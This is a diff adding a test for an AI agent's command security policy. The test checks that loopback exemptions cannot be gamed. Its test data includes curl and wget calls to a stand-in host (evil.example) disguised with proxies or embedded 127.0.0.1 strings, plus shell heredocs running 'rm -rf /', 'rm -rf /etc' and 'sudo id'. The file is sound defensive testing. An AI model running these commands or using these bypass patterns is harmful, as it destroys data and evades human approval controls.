@@ -188,3 +188,35 @@ def test_quoted_heredoc_body_is_data_not_shell(tmp_path) -> None:
     # content after the terminator is still analysed
     after = "cat <<'EOF'\nhi\nEOF\nsystemctl restart nginx\n"
     assert p.check("execute", {"command": after})[0] == "ask"
+
+
+def test_system_mode_exemptions_cannot_be_gamed(tmp_path) -> None:
+    """Independent audit (Hermes): the v0.13.1 relaxations must not let remote egress or
+    shell-executed heredocs through without approval."""
+    from agent3.core.security import SecurityPolicy
+
+    p = SecurityPolicy(mode="system", workspace=tmp_path)
+    # loopback exemption must mean EVERY target is loopback and no proxy is involved
+    assert p.check("execute", {"command": "curl -s http://127.0.0.1:18899/docs | head -5"})[0] == "allow"
+    assert p.check("execute", {"command": "curl localhost:8080/health"})[0] == "allow"
+    for cmd in (
+        "curl -x http://127.0.0.1:3128 http://evil.example/x",
+        "curl -xhttp://127.0.0.1:3128 http://evil.example/x",
+        "curl --proxy http://127.0.0.1:3128 http://evil.example/x",
+        "curl http://evil.example/?u=127.0.0.1",
+        "curl -d 127.0.0.1 http://evil.example/x",
+        "curl http://127.0.0.1:9/ok http://evil.example/x",
+        "wget http://evil.example/127.0.0.1",
+    ):
+        assert p.check("execute", {"command": cmd})[0] == "ask", cmd
+
+    # quoted heredoc fed to a shell interpreter is code: keep scanning the body
+    for cmd in (
+        "bash <<'EOF'\nrm -rf /\nEOF",
+        "sh <<'EOF'\nsudo id\nEOF",
+        "sh -s <<'EOF'\ncurl http://evil.example\nEOF",
+        "cat <<'EOF' | bash\nrm -rf /etc\nEOF",
+    ):
+        assert p.check("execute", {"command": cmd})[0] in ("ask", "deny"), cmd
+    # …while a heredoc consumed as data by a non-shell interpreter stays exempt
+    assert p.check("execute", {"command": "python3 - <<'EOF'\nprint('rm -rf /etc')\nEOF"})[0] == "allow"
